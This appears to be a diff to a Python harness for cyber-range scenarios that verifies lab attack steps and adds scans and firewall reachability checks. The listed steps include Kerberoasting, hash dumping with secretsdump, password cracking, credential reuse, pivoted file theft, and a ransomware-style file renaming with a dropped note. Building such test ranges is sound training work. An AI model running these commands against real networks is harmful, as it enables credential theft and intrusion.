@@ -39,6 +39,7 @@ STEPS: dict[str, list[tuple]] = {
         ("kali", "Kerberoasting", "impacket-GetUserSPNs 'labforge.local/alice:Summer2025!' -dc-ip @DC01@ -request -outputfile tgs.txt"),
         ("kali", "crack it too", f"john tgs.txt {ROCKYOU}"),
         ("kali", "password reuse", "nxc smb DC01 -u it-admin -p Football1"),
+        ("kali", "accounts with a service name", "impacket-GetUserSPNs 'labforge.local/alice:Summer2025!' -dc-ip @DC01@"),
     ],
     "red-team-range": [
         ("kali", "scan", "nmap -Pn --open fw01 web01 db01"),
@@ -54,6 +55,12 @@ STEPS: dict[str, list[tuple]] = {
         ("kali", "list the shares", "proxychains4 -q smbclient -L //DC01 -U 'LABFORGE/carol%Spring2025!'"),
         ("kali", "take the project file", "proxychains4 -q smbclient //DC01/Projects -U 'LABFORGE/carol%Spring2025!' -c 'get nightjar.txt'"),
         ("kali", "read it", "cat nightjar.txt"),
+        ("fw01", "rules of the firewall", "iptables -S"),
+        ("db01", "rules of the database", "iptables -S"),
+        ("web01", "the web server reaches the database", "nc -zv -w 3 db01 3306"),
+        ("web01", "but not its SSH: blocked", "nc -zv -w 3 db01 22"),
+        ("fw01", "the firewall reaches the shop", "nc -zv -w 3 web01 8080"),
+        ("fw01", "but not the database: blocked", "nc -zv -w 3 db01 3306"),
     ],
     "telecom-ad-rts": [
         ("kali", "copy the zone", "dig axfr northtel.example @DNS01"),
@@ -67,6 +74,9 @@ STEPS: dict[str, list[tuple]] = {
         ("kali", "copy the hash of the director", "impacket-secretsdump labforge.local/administrator@DC01 -hashes @HASH@ -just-dc-user dana.reid -just-dc-ntlm -outputfile dana"),
         ("kali", "crack it", f"john dana.ntds --format=NT {ROCKYOU}"),
         ("kali", "read the mailbox", "curl -s -u dana.reid:Princess1 'imap://MAIL01/INBOX;UID=1'"),
+        # The Windows machines are left out: in the GitHub test each has an extra open port, 5900.
+        ("kali", "scan", "nmap -Pn --open fw01 DNS01 MAIL01"),
+        ("fw01", "rules of the firewall", "nft list ruleset"),
     ],
     "edge-breach-to-ransom": [
         ("affiliate", "a short password list", "printf '%s\\n' password vpn2024 cisco admin > words.txt"),
@@ -79,6 +89,7 @@ STEPS: dict[str, list[tuple]] = {
         ("affiliate", "rename the files", rename("proxychains4 -q ")),
         ("affiliate", "write a note", NOTE),
         ("affiliate", "leave the note", f"proxychains4 -q {FILES} -c 'put README-RECOVER.txt; ls'"),
+        ("affiliate", "scan", "nmap -Pn --open vpn-edge files siem"),
     ],
     "qilin-affiliate-replay": [
         ("affiliate", "read the domain login", VPN_LOGIN),
@@ -118,6 +129,8 @@ def follow(slug: str, on, records, addresses: dict[str, str]) -> None:
         # The hole writes the command's output into a page that announced another length, so curl always
         # ends with 18 (transfer cut short) although all of the output is there.
         fine = done.returncode == 0 or (done.returncode == 18 and command.startswith("python3 shop.py "))
+        if title.endswith(": blocked"):
+            fine = done.returncode == 1 and any(word in done.stdout for word in ("timed out", "refused"))
         print("followed" if fine else f"CHECK exit {done.returncode}", f"{host}: {title}", "" if fine else done.stdout[-600:], flush=True)
         for name, pattern in (keep[0] if keep else {}).items():
             if found := re.search(pattern, done.stdout):
